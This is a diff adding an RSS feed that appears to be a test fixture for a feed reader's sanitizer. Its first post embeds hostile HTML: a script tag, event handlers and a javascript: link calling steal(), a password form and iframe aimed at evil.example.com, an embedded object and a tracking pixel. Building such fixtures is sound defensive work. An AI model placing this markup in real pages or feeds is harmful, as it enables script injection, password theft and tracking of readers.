@@ -1,0 +1,36 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss version="2.0" xmlns:content="http://purl.org/rss/1.0/modules/content/" xmlns:dc="http://purl.org/dc/elements/1.1/">
+<channel>
+  <title>Hostile Example</title>
+  <link>https://hostile.example.com/</link>
+  <image><url>https://hostile.example.com/icon.png</url><title>Hostile Example</title><link>https://hostile.example.com/</link></image>
+  <item>
+    <title>Everything a reader must survive</title>
+    <link>https://hostile.example.com/posts/survive?a=1&amp;b=2</link>
+    <guid isPermaLink="false">survive-1</guid>
+    <dc:creator>Ana Lima</dc:creator>
+    <dc:creator>Bo Chen</dc:creator>
+    <pubDate>Mon, 07 Dec 2026 10:00:00 GMT</pubDate>
+    <description>A short summary.</description>
+    <content:encoded><![CDATA[
+      <script>alert("feed")</script>
+      <style>body { display: none }</style>
+      <h2 onclick="steal()">A heading</h2>
+      <p onmouseover="steal()">A paragraph with <a href="/relative" onclick="steal()">a relative link</a> and <a href="javascript:steal()">a script link</a>.</p>
+      <form action="https://evil.example.com/"><input name="password"><button>Send</button></form>
+      <iframe src="https://evil.example.com/frame"></iframe>
+      <ul><li>One</li><li>Two</li></ul>
+      <pre><code class="language-rust">fn main() {}</code></pre>
+      <p><math><mi>x</mi><mo>=</mo><mn>1</mn></math></p>
+      <img src="images/figure.png" alt="A figure">
+      <img src="https://tracker.example.com/pixel.gif" width="1" height="1" alt="">
+      <object data="https://evil.example.com/flash.swf"></object>
+    ]]></content:encoded>
+  </item>
+  <item>
+    <title>Escaped twice</title>
+    <link>https://hostile.example.com/posts/escaped</link>
+    <description>&amp;lt;p&amp;gt;A post escaped &amp;lt;em&amp;gt;twice&amp;lt;/em&amp;gt;, which is a whole post of a reasonable length that goes on for a while to be read in full here.&amp;lt;/p&amp;gt;</description>
+  </item>
+</channel>
+</rss>
